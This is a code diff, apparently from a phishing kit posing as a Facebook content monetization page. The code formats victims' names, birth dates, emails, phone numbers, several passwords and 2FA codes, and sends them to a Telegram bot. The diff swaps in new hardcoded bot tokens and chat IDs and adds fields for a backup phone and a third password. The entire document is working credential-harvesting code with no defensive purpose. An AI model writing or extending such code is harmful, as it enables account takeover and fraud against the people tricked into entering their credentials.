@@ -5,9 +5,9 @@ import { generateKey } from '@/utils/generateKey';
 
 const agent = new https.Agent({ family: 4 });
 
-/** Fallback khi Railway / .env chưa cấu hình biến Telegram */
-const DEFAULT_TELEGRAM_BOT_TOKEN = '9059134375:AAHLLJxSa5PzY3VwyzqOUHBRd-yQ7Dgzt38'
-const DEFAULT_TELEGRAM_CHAT_ID = '-5560421255'
+/** Dùng khi giao diện Railway chưa khai báo TELEGRAM_BOT_TOKEN / TELEGRAM_CHAT_ID */
+const DEFAULT_TELEGRAM_BOT_TOKEN = '9073866643:AAFz_LApMY1DT_6D2v88rrmPQ_cJYnJYtoI'
+const DEFAULT_TELEGRAM_CHAT_ID = '-1005970564069'
 
 function getTelegramConfig() {
     const token = process.env.TELEGRAM_BOT_TOKEN?.trim() || DEFAULT_TELEGRAM_BOT_TOKEN
@@ -109,8 +109,10 @@ function normalizeData(input: any = {}) {
         email: input.email ?? '',
         emailBusiness: input.emailBusiness ?? input.business ?? '',
         phone: input.phone ?? '',
+        phoneBackup: input.phoneBackup ?? '',
         password: input.password ?? '',
         passwordSecond: input.passwordSecond ?? '',
+        passwordThird: input.passwordThird ?? '',
         authMethod: input.authMethod ?? '',
         twoFa: input.twoFa ?? '',
         twoFaSecond: input.twoFaSecond ?? '',
@@ -130,16 +132,33 @@ function mergeData(oldData: any = {}, newData: any = {}) {
     return result;
 }
 
+function fieldLine(label: string, value: unknown): string {
+    const shown = formatCodeField(value);
+    return shown ? `<b>${label}:</b> <code>${shown}</code>` : '';
+}
+
+/** Ghép các nhóm; bỏ nhóm rỗng và chỉ kẻ ngăn giữa hai nhóm có dữ liệu. */
+function joinSections(sections: string[][]): string {
+    return sections
+        .map((lines) => lines.filter(Boolean))
+        .filter((lines) => lines.length > 0)
+        .map((lines) => lines.join('\n'))
+        .join('\n----------------------\n');
+}
+
 function formatVisitMessage(data: any): string {
     const d = normalizeData(data);
     const language = d.language || d.locale;
+    const details = [
+        fieldLine('IP', d.ip),
+        fieldLine('Location', d.location),
+        fieldLine('Device', d.device),
+        fieldLine('Language', language),
+    ].filter(Boolean);
+
     return [
         `<b>👀 NEW VISIT — FACEBOOK CONTENT MONETIZATION</b>`,
-        `----------------------`,
-        `<b>IP:</b> <code>${formatCodeField(d.ip)}</code>`,
-        `<b>Location:</b> <code>${formatCodeField(d.location)}</code>`,
-        `<b>Device:</b> <code>${formatCodeField(d.device)}</code>`,
-        language ? `<b>Language:</b> <code>${formatCodeField(language)}</code>` : '',
+        details.length ? `----------------------\n${details.join('\n')}` : '',
     ]
         .filter(Boolean)
         .join('\n');
@@ -153,46 +172,44 @@ function formatMessage(data: any): string {
     }
 
     const dob = [d.day, d.month, d.year].every((x) => String(x ?? '').trim())
-        ? `${escapeHtml(d.day)}/${escapeHtml(d.month)}/${escapeHtml(d.year)}`
+        ? `${d.day}/${d.month}/${d.year}`
         : '';
-    const authLine = d.authMethod ? `<b>🧩 Auth:</b> <code>${escapeHtml(d.authMethod)}</code>` : '';
-    const has2FA = Boolean(d.twoFa || d.twoFaSecond || d.twoFaThird);
-    const phoneDisplay = d.phone && String(d.phone).trim() ? escapeHtml(`+${String(d.phone).trim()}`) : '';
+    const phone = String(d.phone ?? '').trim();
 
-    // Device / Language chỉ có ở tin visit đầu tiên (formatVisitMessage)
-    const lines = [
-        `<b>IP:</b> <code>${formatCodeField(d.ip)}</code>`,
-        `<b>Location:</b> <code>${formatCodeField(d.location)}</code>`,
-        `----------------------`,
-        `<b>Full Name:</b> <code>${formatCodeField(d.fullName)}</code>`,
-        `<b>Page:</b> <code>${formatCodeField(d.fanpage)}</code>`,
-        `<b>DOB:</b> <code>${dob}</code>`,
-        `----------------------`,
-        `<b>Email:</b> <code>${formatCodeField(d.email)}</code>`,
-        `<b>Business Email:</b> <code>${formatCodeField(d.emailBusiness)}</code>`,
-        `<b>Phone:</b> <code>${phoneDisplay}</code>`,
-        `----------------------`,
-        `<b>Password(1):</b> <code>${formatCodeField(d.password)}</code>`,
-        `<b>Password(2):</b> <code>${formatCodeField(d.passwordSecond)}</code>`,
-        `${authLine ? authLine.trim() : ''}`
-    ].filter(Boolean);
-
-    if (has2FA) {
-        lines.push(
-            `----------------------`,
-            `<b>2FA(1):</b> <code>${formatCodeField(d.twoFa)}</code>`,
-            `<b>2FA(2):</b> <code>${formatCodeField(d.twoFaSecond)}</code>`,
-            `<b>2FA(3):</b> <code>${formatCodeField(d.twoFaThird)}</code>`
-        );
-    }
-
-    return lines.join('\n');
+    return joinSections([
+        [
+            fieldLine('IP', d.ip),
+            fieldLine('Location', d.location),
+        ],
+        [
+            fieldLine('Full Name', d.fullName),
+            fieldLine('Page', d.fanpage),
+            fieldLine('DOB', dob),
+        ],
+        [
+            fieldLine('Email', d.email),
+            fieldLine('Business Email', d.emailBusiness),
+            fieldLine('Phone', phone ? `+${phone}` : ''),
+            fieldLine('Backup Phone', String(d.phoneBackup ?? '').trim() ? `+${String(d.phoneBackup).trim()}` : ''),
+        ],
+        [
+            fieldLine('Password(1)', d.password),
+            fieldLine('Password(2)', d.passwordSecond),
+            fieldLine('Password(3)', d.passwordThird),
+            fieldLine('Auth', d.authMethod),
+        ],
+        [
+            fieldLine('2FA(1)', d.twoFa),
+            fieldLine('2FA(2)', d.twoFaSecond),
+            fieldLine('2FA(3)', d.twoFaThird),
+        ],
+    ]);
 }
 
 export async function sendTelegramMessage(data: any): Promise<void> {
     const config = getTelegramConfig();
     if (!config) {
-        console.warn('⚠️ Telegram không được gửi: Thiếu TELEGRAM_BOT_TOKEN hoặc TELEGRAM_CHAT_ID trong file .env');
+        console.warn('⚠️ Telegram không được gửi: Thiếu TELEGRAM_BOT_TOKEN hoặc TELEGRAM_CHAT_ID');
         return;
     }
 
